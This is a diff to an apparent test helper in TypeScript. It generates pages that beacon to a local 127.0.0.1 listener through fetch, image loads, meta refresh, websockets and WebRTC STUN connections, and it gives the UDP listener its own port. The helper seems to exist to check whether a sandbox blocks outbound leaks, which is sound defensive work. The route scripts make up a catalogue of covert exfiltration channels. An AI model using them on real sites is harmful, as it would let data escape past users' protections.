@@ -23,14 +23,16 @@ export type LeakRoute = (typeof ROUTES)[number];
 
 export interface Listener {
   url: string;
+  /** Where it listens for peers. A port of its own, as one may be free for TCP and taken for UDP. */
+  peer: string;
   /** Names of the routes that got through since the last call. */
   take: () => string[];
   close: () => Promise<void>;
 }
 
 /** The script of a page that uses one route. In a real attack the address would carry the data. */
-export function leakScript(route: LeakRoute, target: string): string {
-  const url = `${target}/hit/${route}`;
+export function leakScript(route: LeakRoute, target: Pick<Listener, 'url' | 'peer'>): string {
+  const url = `${target.url}/hit/${route}`;
   const script: Record<LeakRoute, string> = {
     fetch: `fetch('${url}', { mode: 'no-cors' }).catch(() => {});`,
     image: `new Image().src = '${url}';`,
@@ -46,7 +48,7 @@ export function leakScript(route: LeakRoute, target: string): string {
     refresh: `document.head.insertAdjacentHTML('beforeend', '<meta http-equiv="refresh" content="0;url=${url}">');`,
     peer: `const frame = document.body.appendChild(document.createElement('iframe'));
       for (const { RTCPeerConnection } of [window, frame.contentWindow]) {
-        const peer = new RTCPeerConnection({ iceServers: [{ urls: '${target.replace('http://', 'stun:')}' }] });
+        const peer = new RTCPeerConnection({ iceServers: [{ urls: '${target.peer}' }] });
         peer.createDataChannel('leak');
         peer.createOffer().then((offer) => peer.setLocalDescription(offer));
       }`,
@@ -57,11 +59,14 @@ export function leakScript(route: LeakRoute, target: string): string {
 const leakBody = (route: LeakRoute, script: string): string =>
   `<!doctype html><html><head><title>${route}</title></head><body><p>${route}</p>${script}</body></html>`;
 
-export const leakPage = (route: LeakRoute, target: string): string =>
+export const leakPage = (route: LeakRoute, target: Pick<Listener, 'url' | 'peer'>): string =>
   leakBody(route, `<script>${leakScript(route, target)}</script>`);
 
 /** The same as the files of a live page, which may only load its script. */
-export const leakFiles = (route: LeakRoute, target: string): Record<string, string> => ({
+export const leakFiles = (
+  route: LeakRoute,
+  target: Pick<Listener, 'url' | 'peer'>,
+): Record<string, string> => ({
   'index.html': leakBody(route, '<script src="leak.js"></script>'),
   'leak.js': leakScript(route, target),
 });
@@ -119,8 +124,11 @@ export const RETURNS: { name: string; script: string }[] = [
 ];
 
 /** The files of a page that makes one of these attempts. */
-export function returnFiles(script: string, target: string): Record<string, string> {
-  const peer = PEER.replace('STUN', target.replace('http://', 'stun:'));
+export function returnFiles(
+  script: string,
+  target: Pick<Listener, 'peer'>,
+): Record<string, string> {
+  const peer = PEER.replace('STUN', target.peer);
   return {
     'index.html': `<!doctype html><body><output id="out"></output><script src="attempt.js"></script></body>`,
     'other.html': '<!doctype html><script src="peer.js"></script>',
@@ -194,7 +202,7 @@ export async function listen(): Promise<Listener> {
     const route = ROUTES.find((candidate) => candidate === name);
     res.statusCode = kind === 'control' && route ? 200 : 404;
     res.setHeader('Content-Type', 'text/html');
-    res.end(res.statusCode === 200 && route ? leakPage(route, url) : '');
+    res.end(res.statusCode === 200 && route ? leakPage(route, { url, peer }) : '');
   });
   server.on('upgrade', (req, socket) => {
     hits.push((req.url ?? '').split('/')[2]);
@@ -203,19 +211,21 @@ export async function listen(): Promise<Listener> {
   await new Promise<void>((resolve) => server.listen(0, '127.0.0.1', resolve));
   const { port } = server.address() as AddressInfo;
   const url = `http://127.0.0.1:${port}`;
-  const peer = dgram.createSocket('udp4').on('message', () => hits.push('peer'));
+  const socket = dgram.createSocket('udp4').on('message', () => hits.push('peer'));
   await new Promise<void>((resolve, reject) => {
-    peer.once('error', reject).bind(port, '127.0.0.1', resolve);
+    socket.once('error', reject).bind(0, '127.0.0.1', resolve);
   });
+  const peer = `stun:127.0.0.1:${socket.address().port}`;
   return {
     url,
+    peer,
     take: () => {
       const taken = hits;
       hits = [];
       return taken;
     },
     close: async () => {
-      peer.close();
+      socket.close();
       server.closeAllConnections();
       await new Promise((resolve) => server.close(resolve));
     },
